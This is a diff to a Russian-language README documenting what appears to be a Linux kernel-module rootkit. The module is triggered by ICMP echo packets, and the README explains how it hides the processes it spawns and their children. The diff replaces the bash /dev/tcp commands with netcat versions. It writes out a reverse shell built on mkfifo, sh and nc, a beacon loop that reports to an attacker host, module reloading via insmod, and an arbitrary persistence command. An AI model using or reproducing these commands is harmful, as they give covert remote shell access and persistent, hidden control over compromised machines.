@@ -28,12 +28,12 @@ IPv4 **ICMP Echo Request**, `type = 8`, `code = 0`, линейный skb (`data_
 | `0x05` | `Test` | работает | произвольные данные -> лог `data_len` |
 
 Все actions (кроме Test) запускают скрытый процесс через `call_usermodehelper`
-(`GFP_ATOMIC`, `UMH_NO_WAIT`, `/bin/bash -c`); PID процесса скрывается через
+(`GFP_ATOMIC`, `UMH_NO_WAIT`, `/bin/sh -c`); PID процесса скрывается через
 `init`-колбэк (`on_init -> state::add(current pid)`), его дети — tracepoint
 `sched_process_fork` -> `state::add(child pid)`.
 
-- `RevShell`: `bash -i >& /dev/tcp/<ip>/<port> 0>&1`
-- `BeaconStart`: цикл `while true; do echo bkl > /dev/tcp/<ip>/<port>; sleep <interval>; done`
+- `RevShell`: `f=/tmp/.f$$; rm -f $f; mkfifo $f; sh -i <$f 2>&1 | nc <ip> <port> >$f`
+- `BeaconStart`: цикл `while true; do echo bkl | nc -w 1 <ip> <port>; sleep <interval>; done`
 - `UpdateLkm`: `insmod <path>`
 - `Persistence`: `<command>`
 
